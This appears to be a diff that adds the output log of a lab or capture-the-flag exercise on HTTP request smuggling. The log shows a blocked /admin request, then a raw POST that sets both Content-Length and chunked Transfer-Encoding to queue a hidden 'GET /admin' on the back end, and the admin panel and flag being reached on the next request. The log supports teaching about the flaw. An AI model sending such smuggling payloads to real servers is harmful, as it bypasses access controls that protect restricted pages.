@@ -1,0 +1,28 @@
+[*] Direct request to /admin is blocked by the front-end
+    GET /admin: HTTP/1.1 403 Forbidden
+Content-Length: 21
+
+blocked by front-end
+[*] Attack request. Front-end reads Content-Length bytes (whole body);
+[*] back-end reads chunked and stops at '0', leaving 'GET /admin...' queued
+POST / HTTP/1.1\r\n
+    Host: lab\r\n
+    Content-Length: 36\r\n
+    Transfer-Encoding: chunked\r\n
+    \r\n
+    0\r\n
+    \r\n
+    GET /admin HTTP/1.1\r\n
+    X-Ignore: 
+    response 1: HTTP/1.1 200 OK
+Content-Length: 21
+Connection: keep-alive
+
+you requested POST /
+[*] Next request on the shared back-end connection is glued onto the smuggled prefix
+    response 2: HTTP/1.1 200 OK
+Content-Length: 53
+Connection: keep-alive
+
+admin panel: FLAG{front_and_back_disagree_on_length}
+[+] FLAG: FLAG{front_and_back_disagree_on_length}
